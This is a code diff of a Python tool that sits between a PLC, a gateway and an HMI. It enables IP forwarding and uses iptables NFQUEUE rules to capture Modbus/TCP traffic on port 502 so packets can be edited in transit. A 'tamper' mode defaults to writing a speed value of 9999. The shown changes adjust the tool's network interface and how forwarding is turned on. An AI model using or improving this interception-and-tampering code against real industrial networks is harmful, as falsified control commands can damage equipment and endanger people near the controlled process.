@@ -101,7 +101,7 @@ def handle(pkt, mode, new_speed):
 
 def main():
     ap = argparse.ArgumentParser()
-    ap.add_argument("--iface", default="eth1", help="field interface (10.10.1.0/24)")
+    ap.add_argument("--iface", default="eth0", help="field interface (10.10.1.0/24)")
     ap.add_argument("--mode", choices=["monitor", "tamper"], default="monitor")
     ap.add_argument("--speed", type=int, default=9999)
     args = ap.parse_args()
@@ -117,7 +117,11 @@ def main():
     print(f"    PLC {PLC_IP}={plc_mac}  GW {GW_IP}={gw_mac}  HMI {HMI_IP}={hmi_mac}")
 
     # kernel forwards; we edit in the queue
-    subprocess.run(["sysctl", "-w", "net.ipv4.ip_forward=1"], check=False)
+    try:
+        with open("/proc/sys/net/ipv4/ip_forward", "w") as f:
+            f.write("1")
+    except Exception as e:
+        print(f"[!] could not enable ip_forward ({e}); need NET_ADMIN + writable /proc")
     subprocess.run(["iptables", "-I", "FORWARD", "-p", "tcp", "--dport", "502",
                     "-j", "NFQUEUE", "--queue-num", str(QUEUE_NUM)], check=False)
     subprocess.run(["iptables", "-I", "FORWARD", "-p", "tcp", "--sport", "502",
